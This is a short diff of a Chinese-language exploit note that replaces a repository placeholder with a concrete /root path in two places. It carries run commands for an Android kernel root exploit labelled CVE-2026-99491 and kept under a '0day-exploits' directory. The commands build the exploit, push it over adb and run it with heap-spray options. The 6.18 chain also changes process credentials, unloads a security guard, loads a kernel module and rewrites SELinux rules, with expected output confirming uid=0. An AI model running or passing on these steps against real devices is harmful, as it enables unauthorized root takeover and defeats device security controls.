@@ -51,7 +51,7 @@ AVC 节点布局（5.15）：`ssid@0 tsid@4 tclass@8 avd.allowed@12 auditallow@1
 
 ```bash
 # 5.15 完整 EXP（无子命令，直接跑全链）
-cd <REPO>/domains/0day-exploits/gh-2026-batch/woshigenm__CVE-2026-99491
+cd /root/TGSEC-Qtzuu/domains/0day-exploits/gh-2026-batch/woshigenm__CVE-2026-99491
 make exp && adb push build/exp /data/local/tmp/exp
 adb shell chmod 755 /data/local/tmp/exp
 adb shell /data/local/tmp/exp --spray 4096 --spread 300 --cpu 0 \
@@ -59,7 +59,7 @@ adb shell /data/local/tmp/exp --spray 4096 --spread 300 --cpu 0 \
 adb shell su -c id && adb shell getenforce      # 期望 uid=0 / u:r:ksu:s0 / Enforcing
 
 # 6.18 快链（一条命令跑完发现→改 cred→开窗→reload→卸 guard→加载 KO→修 audio 规则）
-cd <REPO>/domains/0day-exploits/gh-2026-batch/Yunnijian__CVE-2026-99491
+cd /root/TGSEC-Qtzuu/domains/0day-exploits/gh-2026-batch/Yunnijian__CVE-2026-99491
 adb shell '/data/local/tmp/ctest -e /data/local/tmp/agent -f'
 # 期望 [f] fast rc=0 + kernelsu ... Live，之后 Enforcing
 ```
